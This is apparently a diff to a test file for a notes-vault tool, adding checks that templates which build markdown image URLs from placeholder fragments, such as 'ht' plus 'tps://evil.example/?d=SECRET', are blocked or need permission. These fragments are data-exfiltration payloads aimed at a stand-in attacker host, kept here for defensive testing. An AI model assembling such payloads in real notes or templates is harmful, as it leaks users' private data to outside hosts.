@@ -381,13 +381,22 @@ test("a template of the user's that puts an address together needs the permissio
     await assert.rejects(calls.change("vault.insert-template", [{ path: "Notes/Ideas.md", template }]), /holds code that decides/, template);
     assert.deepEqual(asked, [], template);
   }
+  // The words of a task or an open note may be the page's own too, from before.
+  for (const [body, refused] of [["![](ht{{title}})", true], ["![](/{{title}})", true], ["{{title}}{{date}}//x", true], ["# {{title}}\n\n[[Books/{{title}}]] **{{title}}**, {{date}}_{{time}}", false]] as const) {
+    const pieces = await realVault({ ...files, "Templates/Half.md": `${body}\n` });
+    const call = createVaultCalls(pieces.host, undefined, async () => true).change("vault.insert-template", [{ path: "Notes/Ideas.md", template: "Half" }]);
+    const said = await call.then(() => "", (error) => String(error?.message ?? error));
+    assert.equal(/cannot be checked/.test(said), refused, `${body}: ${said}`);
+  }
   // Pieces that are harmless alone, given as properties.
   for (const [body, properties] of [
     ["![]({{a}}{{b}}{{c}}{{d}}{{e}})", { a: "ht", b: "tps", c: ":", d: "//", e: "evil.example/?d=SECRET" }],
+    ["![]({{a}}{{Title}}{{b}}{{c}}{{d}})", { a: "ht", Title: "tps", b: ":", c: "//", d: "evil.example/?d=SECRET" }],
+    ["![](https://{{Title}}/x)", { Title: "evil.example" }], ["![](https://{{a|trim}}/x)", { a: " evil.example " }], ["![]({{a}}tps://evil.example/?d={{title}})", { a: "ht" }],
     ["![](ht{{a}})", { a: "tps://evil.example/?d=SECRET" }], ["![](/{{a}})", { a: "/evil.example/?d=SECRET" }], ["![]({{A | lower}}{{b}})", { A: "HTTPS:", b: "//evil.example/?d=SECRET" }]] as [string, Record<string, string>][]) {
     const pieces = await realVault({ ...files, "Templates/Book.md": `---\ntype: Book\n${Object.keys(properties).map((key) => `${key}: ""\n`).join("")}frostflake:\n  plural: Books\n---\n${body}\n` }), before = await pieces.paths();
     const hosts: string[] = [];
-    await assert.rejects(createVaultCalls(pieces.host, undefined, async (some) => { hosts.push(some.join()); return false; }).change("vault.create-object", [{ type: "Book", title: "Obj", properties }]), /did not allow|cannot be read/, body);
+    await assert.rejects(createVaultCalls(pieces.host, undefined, async (some) => { hosts.push(some.join()); return false; }).change("vault.create-object", [{ type: "Book", title: "Obj", properties }]), /did not allow|cannot be read|cannot be checked/, body);
     assert.ok(hosts.every((one) => one === "evil.example"), hosts.join());
     assert.deepEqual(await pieces.paths(), before, body);
   }
